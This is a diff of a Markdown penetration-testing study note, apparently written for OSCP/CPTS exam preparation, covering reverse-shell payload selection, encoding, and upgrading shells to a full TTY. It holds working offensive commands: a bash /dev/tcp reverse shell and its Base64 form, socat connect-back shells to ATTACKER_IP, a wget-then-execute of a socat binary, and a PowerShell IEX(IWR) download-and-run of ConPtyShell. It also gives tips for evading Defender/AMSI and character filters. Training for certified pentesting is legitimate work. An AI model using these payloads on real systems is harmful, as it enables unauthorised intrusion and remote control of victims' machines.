@@ -9,14 +9,14 @@ Related: [[post_exploitation]] (stabilising in depth) · [[metasploit_msfvenom]]
 
 ## Contents
 
-- [[#Before You Fire Anything|Before You Fire Anything]] (the 90%-of-failures checklist)
+- [[#Before You Fire Anything|Before You Fire Anything]] — [[#2. Where does your payload run?|where it runs]] · [[#3. What's installed on the target?|what to choose]] · [[#4. Will the characters survive the trip?|encoding]] · [[#Blind? Prove execution before sending a shell|blind check]] · [[#Using revshells.com|revshells.com]]
 - [[#Concepts|Concepts]] — [[#Reverse vs Bind|reverse vs bind]] · [[#Staged vs Stageless (msfvenom payloads)|staged vs stageless]] · [[#Cert scope — OSCP vs CPTS|cert scope]]
 - [[#Listeners|Listeners]]
 - [[#Reverse Shell One-Liners|Reverse Shell One-Liners]] — [[#Bash|bash]] · [[#Netcat|nc]] · [[#Python|python]] · [[#PowerShell (Windows)|powershell]] · [[#Perl / PHP / Ruby|perl/php/ruby]]
 - [[#msfvenom — Quick Payloads|msfvenom — Quick Payloads]]
 - [[#Writing a Payload File Cleanly (no quoting hell)|Writing a Payload File Cleanly]]
 - [[#Web Shells|Web Shells]] — [[#PHP|PHP]] · [[#ASPX (IIS / .NET)|ASPX]] · [[#JSP (Tomcat / Java)|JSP]] · [[#Upgrading a Web Shell to a Reverse Shell|upgrade to revshell]]
-- [[#Shell Stabilisation — Quick Reference|Shell Stabilisation]]
+- [[#Upgrading a Shell — from "dumb" to a full TTY|Upgrading a Shell (PTY / TTY)]] — [[#Method 2 — Python PTY + stty (the classic, memorise this)|python + stty]] · [[#Method 3 — no Python: other ways to get a PTY|no python]] · [[#Method 4 — socat (the most stable shell)|socat]] · [[#Method 5 — rlwrap (arrow keys + history, any OS)|rlwrap]] · [[#Windows shells|Windows]] · [[#Upgrade — at a glance|at a glance]]
 - [[#Troubleshooting|Troubleshooting]]
 - [[#Exam Tips (CPTS / OSCP)|Exam Tips]]
 
@@ -24,23 +24,105 @@ Related: [[post_exploitation]] (stabilising in depth) · [[metasploit_msfvenom]]
 
 ## Before You Fire Anything
 
-Four things cause almost every "it won't connect / returns 0 / nothing lands":
+Almost every "it won't connect / nothing lands" comes from one of four things: **wrong IP**, **no listener**, **wrong payload for where it runs**, or **characters mangled on the way**. Check them in this order.
+
+### 1. Your IP and a listener
 
 ```bash
 # ── ATTACKER MACHINE ──────────────────────────────────────────
-ip addr show tun0        # 1. YOUR IP = the VPN tun0 address (10.10.x.x / 10.x on HTB/THM)
-nc -lvnp 4444            # 2. LISTENER FIRST, every time — before you trigger anything
+ip addr show tun0        # YOUR IP = the VPN tun0 address (10.10.x.x on HTB) — not eth0, not the target's subnet
+nc -lvnp 4444            # LISTENER FIRST, every time — before you trigger anything
 ```
 
-1. **Right interpreter.** Check what exists before choosing a one-liner:
-    
-    ```bash
-    # ── TARGET MACHINE ──
-    which bash sh nc ncat python3 python perl php ruby socat 2>/dev/null
-    ```
-    
+### 2. Where does your payload run?
 
-> **In a file → `<?php … ?>`. On the command line → `php -r '…'` / `bash -c '…'`.** Pasting the CLI form (`php -r '...'`) into an uploaded file just prints it — the server needs the `<?php ?>` tags to execute. This cuts both ways for every language.
+This decides the **form** of the payload — the same reverse shell is written differently depending on what executes it.
+
+|Your input ends up…|Example|Payload form|revshells.com → pick|
+|---|---|---|---|
+|In a **system shell** (command injection, `system()`, a cron line, an SSH command)|`; id` works in a ping form|A **shell one-liner** — wrap bash-only syntax in `bash -c '…'` because `sh` (dash) often runs it|**Reverse** tab → `Bash -i` / `nc mkfifo` / `Python3 #1`|
+|In a **file you upload** that the web server executes|upload form, writable FTP/SMB webroot|**Code in the server's language, with its tags** (`<?php … ?>`, `<% … %>`)|`PHP PentestMonkey` / `PHP Ivan Sincek` (PHP) · **MSFVenom** tab → `aspx` / `war`|
+|As **code** inside a language interpreter (`eval`, template injection, a script you can edit)|SSTI, Node `eval`, an editable `.py` run by cron|The **language's own** statements, not a shell command|`Python3 #2`, `node.js`, `PHP proc_open`… — or call `system("bash -c '…'")` from that language|
+|On **Windows** (cmd or PowerShell)|IIS RCE, MSSQL `xp_cmdshell`, Windows service|PowerShell (often **Base64**), or upload `nc.exe` / an `.exe`|`PowerShell #3 (Base64)` · `nc.exe -e` · `Windows ConPty` · MSFVenom `exe`|
+|You can only **upload a binary** / no interpreter|SUID path hijack, service binary, no bash/python|A compiled payload|**MSFVenom** tab → `elf` (Linux) / `exe` (Windows) — match **x64/x86**|
+
+> **The tag rule, both ways:** in a **file** → `<?php … ?>`. On the **command line** → `php -r '…'` / `bash -c '…'`. Paste the CLI form into an uploaded file and the server just prints it as text; paste `<?php` into a shell and it's a syntax error.
+
+### 3. What's installed on the target?
+
+Pick a one-liner that uses something that **exists**.
+
+```bash
+# ── TARGET MACHINE (Linux) ────────────────────────────────────
+which bash sh nc ncat busybox python3 python python2 perl php ruby socat curl wget 2>/dev/null
+nc -h 2>&1 | head -2       # which netcat? ("-e" listed = traditional; OpenBSD has no -e)
+```
+
+```powershell
+# ── TARGET MACHINE (Windows) ──────────────────────────────────
+where powershell nc.exe certutil 2>nul
+$PSVersionTable.PSVersion          # PowerShell version
+[Environment]::Is64BitProcess      # 64-bit? → pick x64 payloads
+```
+
+**Choose by what you found** — names match the dropdown on [revshells.com](https://www.revshells.com/):
+
+|Target has…|First choice|If that fails|Notes|
+|---|---|---|---|
+|**bash**|`Bash -i` wrapped: `bash -c 'bash -i >& /dev/tcp/IP/PORT 0>&1'`|`Bash 196`, `Bash read line`|`/dev/tcp` is bash-only — dies under `sh` without the wrapper|
+|**python3 / python**|`Python3 #1`|`Python #1` (Python 2), `Python3 shortest`|Spawns a **PTY** → half-upgraded from the start|
+|**nc without `-e`** (OpenBSD — most distros)|`nc mkfifo`|`BusyBox nc -e`|The usual one on modern Linux|
+|**nc / ncat with `-e`**|`nc -e` / `ncat -e`|`ncat udp`|Rare today; check `nc -h`|
+|**busybox only** (minimal images, routers, containers)|`BusyBox nc -e`|`busybox sh` + `nc mkfifo`|`busybox` often bundles its own `nc`|
+|**socat**|`socat #2 (TTY)`|`socat #1`|Gives a **fully interactive** shell straight away|
+|**perl**|`Perl`|`Perl no sh`|Common on old/minimal Unix|
+|**php** (CLI)|`PHP proc_open` / `PHP exec`|`PHP shell_exec`, `PHP system`|The fd-3 `PHP exec` form is flaky — see [[#Perl / PHP / Ruby]]|
+|**ruby / node / lua / awk / telnet…**|The matching entry (`Ruby`, `node.js`, `Lua #1`, `Awk`, `telnet`)|—|revshells has a one-liner for each|
+|**Windows + PowerShell**|`PowerShell #3 (Base64)`|`PowerShell #2`, `#4 (TLS)`|Base64 avoids quoting problems; Defender/AMSI may block — then `nc.exe`|
+|**Windows, PowerShell blocked**|Upload `nc.exe` → `nc.exe -e`|MSFVenom `exe`|Get files on → [[file_transfers]]|
+|**Nothing usable**|MSFVenom `elf` / `exe` uploaded and run|—|Stageless (`shell_reverse_tcp`) → catch with `nc`|
+
+### 4. Will the characters survive the trip?
+
+Reverse shells are full of `&`, `>`, `|`, `'`, `"` and spaces — the exact characters URLs, JSON and shell quoting break. revshells.com's **Encoding** dropdown does the conversions below.
+
+|Your payload travels…|Problem|Fix|
+|---|---|---|
+|In a **URL parameter** (`?cmd=`)|`&`, space, `>`, `+` mean other things in URLs|**URL encode** — revshells "URL Encode", or `curl -G … --data-urlencode "cmd=…"`|
+|Through **two layers** (a URL that gets decoded twice, a proxy)|Single encoding gets undone too early|revshells "Double URL Encode"|
+|Through a filter that **blocks characters** or breaks quotes|`'`, `"`, `&` rejected or mangled|**Base64** it: `echo <b64> \| base64 -d \| bash` (Linux)|
+|Into **PowerShell**|Nested quotes|`PowerShell #3 (Base64)` — uses `powershell -e <base64>` (UTF-16LE)|
+|Into a **JSON / XML** body|`"` and `<` break the document|Escape (`\"`) or use the Base64 form|
+
+```bash
+# ── ATTACKER MACHINE — build a Base64 payload by hand ─────────
+echo -n "bash -i >& /dev/tcp/10.10.14.4/4444 0>&1" | base64 -w0
+#   → YmFzaCAtaSA+JiAv...
+# what you send (no quotes/& left to break):
+echo YmFzaCAtaSA+JiAv... | base64 -d | bash
+```
+
+### Blind? Prove execution before sending a shell
+
+No output from your command? Make the target **contact you** first — then you know it runs your commands, and that it can reach your IP.
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+sudo tcpdump -i tun0 icmp                 # then make the target run:  ping -c 2 <your tun0 IP>
+python3 -m http.server 8000               # or:                          curl http://<your IP>:8000/proof
+```
+
+`ICMP echo request` lines / a `GET /proof` in the server log = **code execution confirmed**. Nothing arrives → your command isn't running (fix the injection), or outbound traffic is blocked (try port 80/443, or a bind shell).
+
+### Using revshells.com
+
+1. Enter **IP** (your tun0) and **Port** at the top.
+2. Pick the tab: **Reverse** · **Bind** · **MSFVenom** (copy-ready `msfvenom` commands) · **HoaxShell** (HTTP-based Windows shells).
+3. Filter by **OS** (Linux / Windows / Mac), then pick the payload from the table above.
+4. Set **Shell** (`sh`, `bash`, `cmd`, `powershell`…) and **Encoding** (none / URL / Double URL / Base64).
+5. Copy the matching **Listener** command too (nc, rlwrap, pwncat, socat…) — and start it **before** you fire.
+
+> **Offline exam?** revshells.com needs internet on your machine (fine on OSCP/CPTS, where your machine is online). You can also run it locally: it's open source (`0dayCTF/reverse-shell-generator` on GitHub). The one-liners in this note cover the common cases either way.
 
 ---
 
@@ -351,29 +433,233 @@ curl -G "http://TARGET_IP/shell.php" --data-urlencode "cmd=bash -c 'bash -i >& /
 
 ---
 
-## Shell Stabilisation — Quick Reference
+## Upgrading a Shell — from "dumb" to a full TTY
 
-The full walkthrough (and why each step matters) is in [[post_exploitation]] §1. **Do this before `sudo -l` / `su`** — they need a real TTY, and "Authentication failure" with a correct password usually means you skipped it.
+A **TTY** (or **PTY**, pseudo-terminal) is what makes a terminal behave like a terminal. "Upgrading" means getting one on the target, then making **your** terminal pass keystrokes straight through to it.
+
+**Are you in a real terminal yet?**
 
 ```bash
-# TARGET:     python3 -c 'import pty; pty.spawn("/bin/bash")'
-# TARGET:     Ctrl+Z
-# ATTACKER:   stty raw -echo; fg
-# TARGET:     export TERM=xterm; stty rows <r> columns <c>      # get r/c from `stty size` on your box
+# ── TARGET MACHINE ────────────────────────────────────────────
+tty            # "not a tty" = dumb shell · "/dev/pts/0" = you have a PTY
 ```
 
-**socat — fully stable TTY** (needs socat on the target — transfer a static binary if missing):
+### Pick a method
+
+|Situation|Method|Result|
+|---|---|---|
+|Linux target, any shell|**pwncat-cs** as the listener|Fully automatic upgrade|
+|Linux target, **Python** present|**Python PTY + stty** (the classic)|Full TTY|
+|Linux target, no Python|**`script`** + stty|Full TTY|
+|socat on target (or you can upload it)|**socat**|Best possible TTY|
+|Just need arrow keys/history (any OS)|**rlwrap** on your listener|Partial, but works everywhere|
+|**Windows** target|rlwrap · **ConPtyShell** · evil-winrm|See Windows below|
+
+---
+
+### Method 1 — pwncat (automatic)
+
+Use **pwncat-cs** as your listener instead of `nc`, and it upgrades the shell for you on connect.
 
 ```bash
-# ── ATTACKER MACHINE ──
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+pipx install pwncat-cs          # once
+pwncat-cs -lp 4444              # instead of: nc -lvnp 4444
+#   Ctrl+D switches between the remote shell and pwncat's own prompt (upload/download etc.)
+```
+
+Linux targets only. If it misbehaves, fall back to Method 2.
+
+---
+
+### Method 2 — Python PTY + stty (the classic, memorise this)
+
+Five steps. The thing that trips everyone up: **steps 1, 4 and 5 run in the reverse shell; step 3 runs on YOUR machine.**
+
+```
+STEP 1  (in the reverse shell)   spawn a PTY
+STEP 2  (in the reverse shell)   press Ctrl+Z          → drops you back to YOUR terminal
+STEP 3  (on YOUR machine)        stty raw -echo; fg    → returns you to the shell
+STEP 4  (in the reverse shell)   reset / set TERM
+STEP 5  (in the reverse shell)   set the window size
+```
+
+**Step 1 — spawn a PTY** (try in this order until one works):
+
+```bash
+# ── TARGET MACHINE (in the reverse shell) ─────────────────────
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+python -c 'import pty; pty.spawn("/bin/bash")'          # older boxes: Python 2
+python2 -c 'import pty; pty.spawn("/bin/bash")'
+#   which python python3 python2      ← check what exists first
+```
+
+The prompt changes to a normal `user@host:~$`. You now have a PTY, but Ctrl+C would **still** kill it — keep going.
+
+**Step 2 — suspend it:** press **Ctrl+Z**. You're back on your own Kali prompt; the shell is paused in the background.
+
+**Step 3 — on YOUR machine:**
+
+```bash
+# ── ATTACKER MACHINE (your own terminal, after Ctrl+Z) ────────
+stty raw -echo; fg
+#   screen may look blank or not echo — that's expected, keep going
+```
+
+|Part|Does|
+|---|---|
+|`stty raw`|Your terminal stops interpreting keys itself and sends **everything** (Ctrl+C, arrows, Tab) to the remote shell|
+|`-echo`|Your terminal stops printing what you type — the remote shell does that now, so you don't see everything twice|
+|`fg`|Brings the paused reverse shell back to the foreground|
+
+> **Type it on one line, exactly as shown** (`stty raw -echo; fg`). Kali's default shell is **zsh**; running the two parts separately there can leave your terminal stuck in raw mode.
+
+**Step 4 — fix the terminal type** (press **Enter** once first if the screen is blank):
+
+```bash
+# ── TARGET MACHINE (back in the shell) ────────────────────────
+export TERM=xterm-256color        # or: export TERM=xterm
+export SHELL=/bin/bash
+reset                             # optional: redraws a messed-up screen (if it asks "Terminal type?" → xterm)
+```
+
+`TERM` tells programs what kind of terminal you have — without it, `clear`, `nano` and `vim` misbehave.
+
+**Step 5 — fix the window size** so full-screen programs and long lines display correctly:
+
+```bash
+# ── ATTACKER MACHINE — open a NEW local tab and check your size ─
+stty size                         # e.g. "38 116"  = 38 rows, 116 columns
+
+# ── TARGET MACHINE ────────────────────────────────────────────
+stty rows 38 columns 116          # use YOUR numbers
+```
+
+**Check it worked:** `tty` shows `/dev/pts/N`, arrow keys and Tab work, and **Ctrl+C cancels a command without killing the shell** (test with `sleep 10` then Ctrl+C).
+
+> **After the shell ends**, your own terminal may still be in raw mode (no echo, weird line breaks). Type `reset` and press Enter — even if you can't see what you're typing.
+
+> **Broken PATH** (commands "not found" that should exist)? `export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin`
+
+---
+
+### Method 3 — no Python: other ways to get a PTY
+
+Replace **Step 1** of Method 2 with one of these, then do Steps 2–5 the same way.
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+script -qc /bin/bash /dev/null          # util-linux 'script' — present on almost every Linux
+script /dev/null -c bash                # same, other argument order (some versions want this)
+perl -e 'exec "/bin/bash";'             # perl present
+/bin/bash -i                            # interactive shell — not a real PTY, but better prompts
+```
+
+> `script` normally records a terminal session to a file; pointing it at `/dev/null` just gives you its PTY without saving anything.
+
+---
+
+### Method 4 — socat (the most stable shell)
+
+socat creates a full TTY directly, with no stty steps. It needs socat **on the target** — often missing, so upload a static binary.
+
+```bash
+# ── ATTACKER MACHINE — listener ───────────────────────────────
 socat file:`tty`,raw,echo=0 tcp-listen:4444
-# ── TARGET MACHINE ──
+
+# ── TARGET MACHINE — connect back ─────────────────────────────
 socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:ATTACKER_IP:4444
 ```
 
-**Windows:** `rlwrap nc -lvnp 4444` on your side; ConPtyShell for a true interactive console.
+No socat on the target? Get a **static** build (runs without libraries) onto it first:
 
-**Shell → Meterpreter** (⚠️ OSCP: one-use Metasploit): `use post/multi/manage/shell_to_meterpreter` → `set SESSION <id>` → `run`.
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+# download a static socat binary in advance (e.g. from the andrew-d/static-binaries GitHub repo), then:
+python3 -m http.server 8000
+
+# ── TARGET MACHINE ────────────────────────────────────────────
+wget http://ATTACKER_IP:8000/socat -O /tmp/socat && chmod +x /tmp/socat
+/tmp/socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:ATTACKER_IP:4444
+```
+
+Transfer methods → [[file_transfers]].
+
+> **Best practice:** use your first dumb shell to fire a **second, socat** shell — then you have a stable one and a spare.
+
+---
+
+### Method 5 — rlwrap (arrow keys + history, any OS)
+
+`rlwrap` adds history and arrow-key editing to **your listener**. It's not a real TTY (Ctrl+C still kills the shell; `su`/`sudo` may still fail), but it works on **any** target, including Windows.
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+sudo apt install rlwrap
+rlwrap nc -lvnp 4444              # use this as your listener
+rlwrap -cAr nc -lvnp 4444         # + filename completion, better handling of prompts
+```
+
+---
+
+### Windows shells
+
+The Linux PTY tricks **don't exist on Windows**. Options, from easiest to best:
+
+|Option|How|You get|
+|---|---|---|
+|**rlwrap**|`rlwrap nc -lvnp 4444`|History + arrows; Ctrl+C still kills it|
+|**evil-winrm**|Once you have creds and WinRM (5985) is open → [[enumeration]] (WinRM)|Proper PowerShell session with upload/download|
+|**ConPtyShell**|Below|Fully interactive console (Ctrl+C, Tab, arrows)|
+
+**ConPtyShell** — a fully interactive Windows reverse shell (Windows 10 / Server 2019 and newer):
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+# get Invoke-ConPtyShell.ps1 in advance (antonioCoco/ConPtyShell on GitHub) and serve it:
+python3 -m http.server 8000
+stty raw -echo; (stty size; cat) | nc -lvnp 3001     # special listener: sends your terminal size first
+```
+
+```powershell
+# ── TARGET MACHINE (PowerShell, from your existing shell) ─────
+IEX(IWR http://ATTACKER_IP:8000/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell ATTACKER_IP 3001
+```
+
+> Defender often flags it — if it's blocked, stick with rlwrap or evil-winrm. When you exit, type `reset` in your terminal.
+
+---
+
+### Shell → Meterpreter
+
+⚠️ **OSCP: one-use Metasploit** — keep plain shells unless this is your Metasploit machine.
+
+```bash
+# ── ATTACKER MACHINE (msfconsole, shell caught by multi/handler) ─
+use post/multi/manage/shell_to_meterpreter
+set SESSION <id>
+run
+#   quick version: sessions -u <id>
+```
+
+---
+
+### Upgrade — at a glance
+
+```bash
+# Linux, Python present (the one to memorise)
+python3 -c 'import pty; pty.spawn("/bin/bash")'    # TARGET
+# Ctrl+Z                                              # TARGET → drops to your box
+stty raw -echo; fg                                   # YOUR BOX (one line)
+export TERM=xterm-256color                           # TARGET (press Enter first if blank)
+stty rows <r> columns <c>                            # TARGET — numbers from `stty size` on your box
+
+# No Python
+script -qc /bin/bash /dev/null                       # TARGET, then the same Ctrl+Z / stty steps
+
+# Terminal broken after exiting?
+reset                                                # YOUR BOX
+```
 
 ---
 
@@ -388,7 +674,11 @@ socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:ATTACKER_IP:4444
 |Uploaded file prints as text instead of running|CLI form in a file, or wrong extension|File needs `<?php … ?>`; use `.phtml`/`.php5` if `.php` blocked|
 |`nc -e` → `invalid option -- 'e'`|OpenBSD netcat (no `-e`)|mkfifo + nc one-liner|
 |Nothing connects on 4444, other ports fine|Egress filtering|Listen on **443 / 80 / 8080**|
-|Shell is dumb (no tab, Ctrl-C kills it)|Not a real TTY yet|Stabilise (section above)|
+|Shell is dumb (no tab, Ctrl-C kills it)|Not a real TTY yet|Upgrade it (Method 2: python PTY → Ctrl+Z → `stty raw -echo; fg`)|
+|`python: command not found` while upgrading|No Python (or only `python3`/`python2`)|`which python3 python2`; or `script -qc /bin/bash /dev/null`|
+|After `stty raw -echo; fg` the screen is blank|Normal — the shell is waiting|Press Enter, then `export TERM=xterm`|
+|Your own terminal is broken after the shell closes|Still in raw mode|Type `reset` + Enter (even if you can't see it)|
+|`vim`/`nano` garbled, lines wrap wrongly|`TERM` / window size not set|`export TERM=xterm-256color` · `stty rows R columns C`|
 |`sudo -l`/`su` says auth failure with right password|No TTY|Stabilise first|
 |Windows one-liner silently fails|Defender/AMSI blocked it|`nc.exe -e cmd`, msfvenom `.exe`, or `-EncodedCommand`|
 |Reverse shell won't route (pivot/CPTS)|Target can't reach your `tun0` through the proxy|Bind shell + `proxychains`, or catch on the pivot host|
@@ -406,7 +696,7 @@ socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:ATTACKER_IP:4444
 - **Port 4444 blocked? Try 443 / 80.**
 - **Find the real webroot in the server config** before writing a shell — defaults vary by distro and install method.
 - **Stageless + netcat (and msfvenom is fine)** keeps your one Metasploit use for when you truly need it (OSCP).
-- **Stabilise before `sudo -l`/`su`** — they need a real TTY.
+- **Upgrade before `sudo -l`/`su`** — they need a real TTY. Memorise: python PTY → Ctrl+Z → `stty raw -echo; fg` → `export TERM=xterm` → `stty rows/columns`.
 - **CPTS pivots:** a reverse shell may not route back through a SOCKS proxy — think bind shell + `proxychains`, or catch on the pivot.
 - **Track every shell/file you drop** — remove them at the end and list them in the report.
 - **Target has an unusual interpreter?** Search the InternalAllTheThings reverse shell cheatsheet for it before giving up.
